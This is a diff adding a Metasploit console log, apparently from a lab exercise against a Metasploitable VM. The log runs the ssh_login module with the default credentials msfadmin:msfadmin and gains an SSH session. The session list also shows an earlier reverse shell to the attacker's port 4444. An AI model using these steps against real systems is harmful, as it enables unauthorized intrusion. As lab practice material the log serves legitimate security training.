@@ -1,0 +1,30 @@
+resource (/tmp/p4.rc)> echo === 4.4 privilege escalation: reuse the account the enumeration exposed ===
+[*] exec: echo === 4.4 privilege escalation: reuse the account the enumeration exposed ===
+
+=== 4.4 privilege escalation: reuse the account the enumeration exposed ===
+resource (/tmp/p4.rc)> use auxiliary/scanner/ssh/ssh_login
+resource (/tmp/p4.rc)> set USERNAME msfadmin
+USERNAME => msfadmin
+resource (/tmp/p4.rc)> set PASSWORD msfadmin
+PASSWORD => msfadmin
+resource (/tmp/p4.rc)> set STOP_ON_SUCCESS true
+STOP_ON_SUCCESS => true
+resource (/tmp/p4.rc)> set CreateSession true
+CreateSession => true
+resource (/tmp/p4.rc)> run
+[*] 192.168.175.135:22    - Starting bruteforce
+[*] 192.168.175.135:22 SSH - Testing User/Pass combinations
+[+] 192.168.175.135:22    - Success: 'msfadmin:msfadmin' 'uid=1000(msfadmin) gid=1000(msfadmin) groups=4(adm),20(dialout),24(cdrom),25(floppy),29(audio),30(dip),44(video),46(plugdev),107(fuse),111(lpadmin),112(admin),119(sambashare),1000(msfadmin) Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux '
+[*] SSH session 2 opened (192.168.175.131:43569 -> 192.168.175.135:22) at 2026-12-26 06:42:07 -0500
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/p4.rc)> sleep 10
+resource (/tmp/p4.rc)> sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type            Information                        Connection
+  --  ----  ----            -----------                        ----------
+  1         shell cmd/unix                                     192.168.175.131:4444 -> 192.168.175.135:39467 (192.168.175.135)
+  2         shell linux     SSH msfadmin @ 192.168.175.135:22  192.168.175.131:43569 -> 192.168.175.135:22 (192.168.175.135)
